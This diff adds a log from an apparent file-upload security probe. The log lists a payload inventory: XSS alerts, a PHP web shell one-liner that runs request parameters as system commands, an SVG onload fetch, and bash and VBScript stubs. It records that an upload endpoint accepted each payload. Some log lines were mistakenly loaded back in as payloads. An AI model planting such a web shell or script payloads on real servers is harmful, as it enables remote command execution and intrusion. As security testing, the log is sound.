@@ -1,0 +1,46 @@
+---
+[2026-04-26T21:26:14.998342] SKIPPED
+No payload files found yet. Add .txt or .payload files to enable this area.
+---
+[2026-04-26T21:30:47.890608] Payload inventory
+Loaded 12 payload entries.
+Payload sample: <script>alert(1)</script>
+Payload sample: <?php system($_GET['cmd']); ?>
+Payload sample: <svg/onload=fetch('http://example.com')>
+Payload sample: {"test":"<script>alert(1)</script>"}
+Payload sample: public class Test { public static void main(String[] args) { System.out.println("owned"); } }
+Payload sample: #!/bin/bash
+Payload sample: echo hacked
+Payload sample: Set oShell = CreateObject("WScript.Shell")
+Payload sample: oShell.Run "calc.exe"
+Payload sample: ---
+Payload sample: [2026-04-26T21:26:14.998342] SKIPPED
+Payload sample: No payload files found yet. Add .txt or .payload files to enable this area.
+---
+[2026-04-26T22:03:46.317483] Upload execution probe - /spPostUploadMultipleFiles
+Loaded 9 payload entries.
+Testing endpoint: /spPostUploadMultipleFiles
+Payload: <script>alert(1)</script>
+MIME: application/octet-stream
+Status: 200
+Body: {"success":true,"data":[177]}
+Payload: <?php system($_GET['cmd']); ?>
+MIME: application/octet-stream
+Status: 200
+Body: {"success":true,"data":[178]}
+Payload: <svg/onload=fetch('http://example.com')>
+MIME: application/octet-stream
+Status: 200
+Body: {"success":true,"data":[179]}
+Payload: {"test":"<script>alert(1)</script>"}
+MIME: application/octet-stream
+Status: 200
+Body: {"success":true,"data":[180]}
+Payload: public class Test { public static void main(String[] args) { System.out.println("owned"); } }
+MIME: application/octet-stream
+Status: 200
+Body: {"success":true,"data":[181]}
+Payload: #!/bin/bash
+MIME: application/octet-stream
+Status: 200
+Body: {"success":true,"data":[182]}
